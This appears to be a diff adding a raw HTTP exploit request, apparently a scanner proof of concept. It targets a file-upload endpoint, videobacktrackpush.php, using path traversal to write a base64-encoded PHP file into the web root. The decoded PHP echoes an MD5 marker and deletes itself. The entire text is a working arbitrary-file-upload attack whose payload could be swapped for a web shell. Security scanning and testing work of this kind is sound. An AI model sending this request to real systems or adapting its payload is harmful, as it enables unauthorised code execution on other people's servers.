@@ -1,0 +1,10 @@
+POST /php/videobacktrackpush.php HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Content-Length: 187
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Opera/8.54.(X11; Linux i686; fur-IT) Presto/2.9.160 Version/12.00
+
+jsondata[caller]=1&jsondata[callee]=../../../../../../ICPAS/Wnmp/WWW&jsondata[videoname]=IEh1al.php&jsondata[videocontent]=PD9waHAgZWNobyBtZDUoMTAwODY2Nik7dW5saW5rKF9fRklMRV9fKTs/Pg%3d%3d
